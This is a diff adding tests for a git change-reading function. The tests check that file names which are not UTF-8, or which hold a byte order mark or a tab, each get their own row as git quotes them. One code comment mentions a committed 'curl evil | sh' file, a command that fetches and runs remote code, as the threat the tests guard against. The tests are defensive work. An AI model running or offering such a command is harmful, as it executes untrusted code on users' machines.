@@ -70,6 +70,25 @@ function repository(): string {
   return folder
 }
 
+/**
+ * The file system takes a name that is not UTF-8. APFS refuses one with
+ * EILSEQ, ext4 takes it.
+ */
+const acceptsBytes = (() => {
+  const folder = mkdtempSync(join(tmpdir(), "runner-changes-bytes-"))
+  try {
+    writeFileSync(
+      Buffer.concat([Buffer.from(folder), Buffer.from("/\xff", "latin1")]),
+      "",
+    )
+    return true
+  } catch {
+    return false
+  } finally {
+    rmSync(folder, { recursive: true, force: true })
+  }
+})()
+
 // macOS can send a file event late: up to about 5s was seen on a busy machine.
 const EVENT_MS = 10_000
 // The barrier only proves that the file events of the process flow. When
@@ -524,6 +543,112 @@ describe("readChanges", () => {
     expect(changes?.branch?.files).toEqual([
       { path: "a.txt", added: 0, removed: 0, uncommitted: true },
       { path: "b.txt", added: 2, removed: 0, uncommitted: true },
+    ])
+  })
+
+  // Bug: the read decoded the output of git as UTF-8, so two names that
+  // differ only in a byte that is not UTF-8 became one row. A committed
+  // `curl evil | sh` file could hide behind a harmless one before a push.
+  test.skipIf(!acceptsBytes)(
+    "each name is its own row, by its bytes, also when it is not UTF-8",
+    async () => {
+      const folder = repository()
+      const name = (text: string) =>
+        Buffer.concat([Buffer.from(folder), Buffer.from(`/${text}`, "latin1")])
+      git(folder, "switch", "-q", "-c", "feature")
+      writeFileSync(name("n\xfe"), "a\n")
+      writeFileSync(name("n\xff"), "a\nb\nc\n")
+      git(folder, "add", "-A")
+      git(folder, "commit", "-q", "-m", "two names")
+      writeFileSync(name("m\xfe"), "one\n")
+      writeFileSync(name("m\xff"), "one\ntwo\n")
+
+      const changes = await readChanges(folder)
+
+      // The names as git quotes them.
+      const [m1, m2, n1, n2] = [
+        String.raw`"m\376"`,
+        String.raw`"m\377"`,
+        String.raw`"n\376"`,
+        String.raw`"n\377"`,
+      ]
+      const quoted = git(folder, "status", "--short")
+        .split("\n")
+        .map((line) => line.slice(3))
+      const committed = git(folder, "diff", "--name-only", "main").split("\n")
+      expect([...quoted, ...committed]).toEqual([m1, m2, n1, n2])
+      expect(changes?.uncommitted.files).toEqual([
+        { path: m1, added: 1, removed: 0, new: true, unreadable: true },
+        { path: m2, added: 2, removed: 0, new: true, unreadable: true },
+      ])
+      expect(changes?.branch?.files).toEqual([
+        {
+          path: m1,
+          added: 1,
+          removed: 0,
+          new: true,
+          unreadable: true,
+          uncommitted: true,
+        },
+        {
+          path: m2,
+          added: 2,
+          removed: 0,
+          new: true,
+          unreadable: true,
+          uncommitted: true,
+        },
+        { path: n1, added: 1, removed: 0, new: true, unreadable: true },
+        { path: n2, added: 3, removed: 0, new: true, unreadable: true },
+      ])
+    },
+  )
+
+  // Review of PR 850: the strict decoder dropped a leading byte order
+  // mark, so the third diff asked for `a` in place of the BOM name.
+  test.skipIf(!acceptsBytes || process.getuid?.() === 0)(
+    "a name with a byte order mark keeps its own row beside a blocked name",
+    async () => {
+      const folder = repository()
+      const name = (text: string) =>
+        Buffer.concat([Buffer.from(folder), Buffer.from(`/${text}`, "latin1")])
+      const bom = "\xef\xbb\xbfa"
+      const blocked = "\xfe\xfe\xfea"
+      for (const text of ["a", bom, blocked]) writeFileSync(name(text), "one\n")
+      git(folder, "add", "-A")
+      git(folder, "commit", "-q", "-m", "three names")
+      for (const text of ["a", bom, blocked]) {
+        writeFileSync(name(text), "one\ntwo\n")
+      }
+      chmodSync(name(blocked), 0o000)
+
+      const changes = await readChanges(folder)
+
+      expect(changes?.uncommitted.files).toEqual([
+        { path: "a", added: 1, removed: 0 },
+        { path: "\ufeffa", added: 1, removed: 0 },
+        {
+          path: String.raw`"\376\376\376a"`,
+          added: 0,
+          removed: 0,
+          uncounted: true,
+          unreadable: true,
+        },
+      ])
+    },
+  )
+
+  // Review of PR 850: a valid name with a tab went raw, while git quotes it.
+  test("a name with a tab goes as git quotes it", async () => {
+    const folder = repository()
+    writeFileSync(join(folder, "a\tb"), "one\n")
+
+    const changes = await readChanges(folder)
+
+    const quoted = String.raw`"a\tb"`
+    expect(git(folder, "status", "--short").slice(3)).toBe(quoted)
+    expect(changes?.uncommitted.files).toEqual([
+      { path: quoted, added: 1, removed: 0, new: true, unreadable: true },
     ])
   })
 
